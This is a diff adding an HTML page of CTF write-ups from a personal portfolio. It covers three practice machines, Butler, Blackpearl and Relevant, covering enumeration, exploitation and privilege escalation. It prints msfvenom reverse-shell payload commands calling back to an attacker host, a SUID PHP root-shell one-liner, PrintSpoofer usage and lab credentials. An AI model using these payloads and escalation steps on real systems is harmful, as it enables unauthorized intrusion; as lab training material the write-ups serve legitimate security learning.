@@ -1,0 +1,186 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>CTF write-ups | Johnny Tavares</title><link rel="stylesheet" href="../styles.css"><style>.ctf-content.active{display:block}.ctf-card{scroll-margin-top:120px}.ctf-grid{display:block}.ctf-card{margin-bottom:24px}.archive-nav{display:flex;gap:24px;align-items:center;padding:24px 28px;max-width:1200px;margin:auto}.archive-nav a{color:var(--text-secondary);text-decoration:none}</style></head><body><nav class="archive-nav" aria-label="Main navigation"><a class="logo" href="../index.html">JT.</a><a href="../index.html">← Portfolio</a><a href="../blog/index.html">Writing</a></nav><main>        <section id="ctf" class="section">
+            <div class="section-header">
+                <h1 class="section-title">CTF Write-ups</h1>
+                <p class="section-subtitle">Notes from practice machines and security challenges.</p>
+            </div>
+
+            <div class="ctf-grid">
+                <div class="ctf-card">
+                    <div class="ctf-header" role="button" tabindex="0" aria-expanded="false" onkeydown="if(event.key === 'Enter' || event.key === ' '){event.preventDefault();this.click()}" onclick="toggleCTF('ctf-butler')">
+                        <div>
+                            <h3 class="ctf-title">Butler</h3>
+                            <p class="ctf-tactics">Unquoted service path escalation, msfvenom payload generation</p>
+                        </div>
+                        <span class="expand-icon">▼</span>
+                    </div>
+                    <div id="ctf-butler" class="ctf-content">
+                        <h2>Initial Enumeration</h2>
+                        <p>The first step was running an <strong>nmap scan</strong> to check open ports on the machine. The scan revealed <strong>port 8080</strong> running <strong>HTTP</strong>, which was hosting a <strong>Jenkins</strong> service. With Jenkins running, I decided to attempt a <strong>brute force attack</strong> on the login page using <strong>Burp Suite</strong>.</p>
+
+                        <h3>Brute Forcing with Burp Suite</h3>
+                        <p>Using a <strong>Cluster Bomb attack</strong> in Burp Suite, I tried a few common usernames and passwords. After some testing, the valid credentials turned out to be:</p>
+                        <ul>
+                            <li><strong>Username:</strong> jenkins</li>
+                            <li><strong>Password:</strong> jenkins</li>
+                        </ul>
+
+                        <h2>Exploitation</h2>
+                        <p>Once logged into Jenkins, I searched for known <strong>Jenkins exploits</strong>. There is a vulnerability that allows us to gain a <strong>reverse shell</strong> through the Jenkins <strong>console</strong> in the settings. This vulnerability gave me system access, and I was now logged in as the user <strong>butler</strong>.</p>
+
+                        <h2>Privilege Escalation</h2>
+                        <h3>Step 1: Downloading and Hosting WinPEAS</h3>
+                        <p>First, I downloaded <strong>winpeas</strong>, a tool designed for privilege escalation enumeration on Windows. To make <strong>winpeas</strong> available to the machine, I hosted a <strong>Python HTTP server</strong>:</p>
+                        <pre><code>python -m http.server 80</code></pre>
+
+                        <h3>Step 3: Unquoted Service Path Attack</h3>
+                        <p>I discovered that the <strong>WiseCare</strong> service had an <strong>unquoted service path</strong> vulnerability, which is a common privilege escalation vector in Windows environments.</p>
+                        <img src="../Images/Buter_WiseCare.png" alt="WiseCare Vulnerability Screenshot">
+
+                        <h3>Step 4: Generating Malicious Payload with msfvenom</h3>
+                        <p>To take advantage of this, I used <strong>msfvenom</strong> to generate a <strong>reverse shell payload</strong>. The payload I generated was designed to execute a shell on my machine with <strong>SYSTEM</strong> privileges when the vulnerable service starts:</p>
+                        <pre><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.206.128 LPORT=7777 -f exe > Wise.exe</code></pre>
+
+                        <h3>Step 5: Transferring the Payload</h3>
+                        <p>I then transferred the <strong>Wise.exe</strong> payload to the <strong>WiseCare</strong> folder located in <code>Program Files (x86)</code>. To do this, I hosted the <strong>Wise.exe</strong> file again using the Python HTTP server, and then used <strong>certutil.exe</strong> to download the payload.</p>
+
+                        <h3>Step 6: Stopping and Restarting the Vulnerable Service</h3>
+                        <p>I stopped the <strong>WiseBootAssistant</strong> service using the following command:</p>
+                        <pre><code>sc stop WiseBootAssistant</code></pre>
+                        <p>Then, I restarted the service with:</p>
+                        <pre><code>sc start WiseBootAssistant</code></pre>
+                        <p>When the service started, it executed the <strong>Wise.exe</strong> payload, which resulted in a <strong>SYSTEM shell</strong> being returned to me.</p>
+                    </div>
+                </div>
+
+                <div class="ctf-card">
+                    <div class="ctf-header" role="button" tabindex="0" aria-expanded="false" onkeydown="if(event.key === 'Enter' || event.key === ' '){event.preventDefault();this.click()}" onclick="toggleCTF('ctf-blackpearl')">
+                        <div>
+                            <h3 class="ctf-title">Blackpearl</h3>
+                            <p class="ctf-tactics">Virtual hosting with /etc/hosts, SUID exploit using PHP</p>
+                        </div>
+                        <span class="expand-icon">▼</span>
+                    </div>
+                    <div id="ctf-blackpearl" class="ctf-content">
+                        <h2>Initial Enumeration</h2>
+                        <p><strong>Nmap</strong> scan reveals open ports <strong>22, 53, and 80</strong>. Port 53 will come into play later.</p>
+                        <h3>Directory Busting</h3>
+                        <p>Source code on port <strong>80</strong> reveals an email address.</p>
+                        <p>Started <strong>directory busting</strong>, but <strong>dirbuster didn't work</strong>. <strong>ffuf</strong> did, likely because the target (like <code>/secret</code>) had no file extension. Seems like ffuf handles this better.</p>
+                        <p>The <code>/secret</code> directory gave no useful results.</p>
+
+                        <h3>Recon on Port 53</h3>
+                        <p>Using <strong>dnsrecon</strong>, found a new virtual host entry.</p>
+                        <p>Edited <code>/etc/hosts</code> with <code>sudo nano /etc/hosts</code> to add the machine's IP and domain (e.g., <code>blackpearl.tcm</code>) to our local DNS records.</p>
+                        <p>After restarting the browser and visiting <code>http://blackpearl.tcm</code>, an info page appeared.</p>
+                        <p>Ran <strong>ffuf</strong> again on this domain and discovered a directory called <code>/navigate</code>.</p>
+                        <p>The site was using <strong>Navigate CMS</strong>, which has a known Metasploit exploit.</p>
+
+                        <h2>Exploitation</h2>
+                        <p>Used Metasploit's <code>navigate_cms_rce</code> module.</p>
+                        <ul>
+                            <li>Set <code>RHOST</code> to the machine's IP.</li>
+                            <li>Set <code>VHOST</code> to <code>blackpearl.tcm</code>.</li>
+                        </ul>
+                        <p>Ran the module and got a shell. Used the <code>shell</code> command to interact with it.</p>
+                        <p>To get a TTY shell, grabbed a Python one-liner online and updated it to use <code>/bin/bash</code>:</p>
+                        <pre><code>python -c 'import pty; pty.spawn("/bin/bash")'</code></pre>
+
+                        <h2>Privilege Escalation</h2>
+                        <p>Moved into <code>/tmp</code> and ran <strong>linpeas</strong> from the host machine.</p>
+                        <ul>
+                            <li>Used <code>chmod +x</code> to make it executable.</li>
+                            <li>Ran with <code>./linpeas.sh</code>.</li>
+                        </ul>
+                        <p>In the SUID section, found a red-highlighted binary: <code>/usr/bin/php</code>.</p>
+                        <p>Checked <strong>GTFOBins</strong> and found a suitable exploit for SUID PHP:</p>
+                        <pre><code>/usr/bin/php7.3 -r "pcntl_exec('/bin/sh', ['-p']);"</code></pre>
+                        <p>This gave a root shell. From there, <code>cd /root</code> to grab the flag.</p>
+                    </div>
+                </div>
+
+                <div class="ctf-card">
+                    <div class="ctf-header" role="button" tabindex="0" aria-expanded="false" onkeydown="if(event.key === 'Enter' || event.key === ' '){event.preventDefault();this.click()}" onclick="toggleCTF('ctf-relevant')">
+                        <div>
+                            <h3 class="ctf-title">RELEVANT</h3>
+                            <p class="ctf-tactics">Active Directory enumeration via SMB, ASPX reverse shells, Windows privilege escalation using SeImpersonatePrivilege (PrintSpoofer)</p>
+                        </div>
+                        <span class="expand-icon">▼</span>
+                    </div>
+                    <div id="ctf-relevant" class="ctf-content">
+                        <h2>Initial Enumeration</h2>
+                        <ul>
+                            <li>Enumerated SMB shares anonymously using <pre><code>smbclient -L 10.10.230.117 -N</code></pre></li>
+                            <li>Found a custom SMB share: <code>nt4wrksv</code></li>
+                            <li>Domain name: <strong>RELEVANT</strong></li>
+                            <li>SMB signing was <strong>disabled</strong></li>
+                            <li>Anonymous and guest access was allowed to the <code>nt4wrksv</code> share</li>
+                        </ul>
+                        <img src="../Images/relevant_smbclient.png" alt="SMB Client Output">
+
+                        <h2>Credentials Discovered</h2>
+                        <ul>
+                            <li>Bob: <code>!P@$W0rD!123</code> (Low-privilege user)</li>
+                            <li>Bill: <code>Juw4nnaM4n420696969!$$</code></li>
+                        </ul>
+
+                        <p>Unfortunately initial post-compromise techniques such as Kerberoasting, AS-REP Roasting, secretsdump, etc, yielded no viable attack paths or privilege escalation opportunities.</p>
+
+                        <h2>Web Enumeration</h2>
+                        <ul>
+                            <li>Performed directory busting on ports <strong>80</strong> and <strong>49663</strong></li>
+                            <li>Discovered <code>nt4wrksv</code> in web directories — linked to SMB share</li>
+                            <li>Confirmed upload access via SMB to the web root</li>
+                        </ul>
+
+                        <h2>Exploitation</h2>
+                        <p>Uploaded an <strong>ASPX reverse shell</strong> using SMB which is ideal for IIS/ASP.NET targets.</p>
+                        <pre><code>msfvenom -p windows/shell_reverse_tcp LHOST=10.10.230.117 LPORT=10.6.36.131 -f aspx > shell.aspx</code></pre>
+                        <p>Triggered the reverse shell through the exposed web path tied to <code>nt4wrksv</code>.</p>
+                        <img src="../Images/relevant_priv.png" alt="Privilege Escalation Screenshot">
+
+                        <h2>Privilege Escalation</h2>
+                        <ul>
+                            <li>Token impersonation attempts failed</li>
+                            <li>Attempted PrintNightmare exploit — caught by AV, even with a custom DLL</li>
+                            <li>Used <strong>PrintSpoofer</strong> successfully — achieved <strong>NT AUTHORITY\SYSTEM</strong></li>
+                        </ul>
+                        <pre><code>PrintSpoofer64.exe -i -c cmd</code></pre>
+                        <img src="../Images/relevant_nt_authority.png" alt="NT Authority System Screenshot">
+                    </div>
+                </div>
+            </div>
+        </section>
+
+</main><script>        // CTF toggle functionality
+        function toggleCTF(ctfId) {
+            const content = document.getElementById(ctfId);
+            const icon = content.previousElementSibling.querySelector('.expand-icon');
+            document.querySelectorAll('.ctf-header').forEach(header => header.setAttribute('aria-expanded', 'false'));
+            content.previousElementSibling.setAttribute('aria-expanded', String(!content.classList.contains('active')));
+
+            if (content.classList.contains('active')) {
+                content.classList.remove('active');
+                icon.classList.remove('rotated');
+            } else {
+                // Close all other CTF sections
+                document.querySelectorAll('.ctf-content').forEach(section => {
+                    section.classList.remove('active');
+                });
+                document.querySelectorAll('.expand-icon').forEach(expandIcon => {
+                    expandIcon.classList.remove('rotated');
+                });
+
+                // Open the clicked section
+                content.classList.add('active');
+                icon.classList.add('rotated');
+            }
+        }
+
+function openLinkedWriteup() {
+ const id = location.hash.slice(1);
+ const content = document.getElementById(id);
+ if (content && content.classList.contains('ctf-content') && !content.classList.contains('active')) toggleCTF(id);
+}
+openLinkedWriteup();
+window.addEventListener('hashchange', openLinkedWriteup);
+</script></body></html>
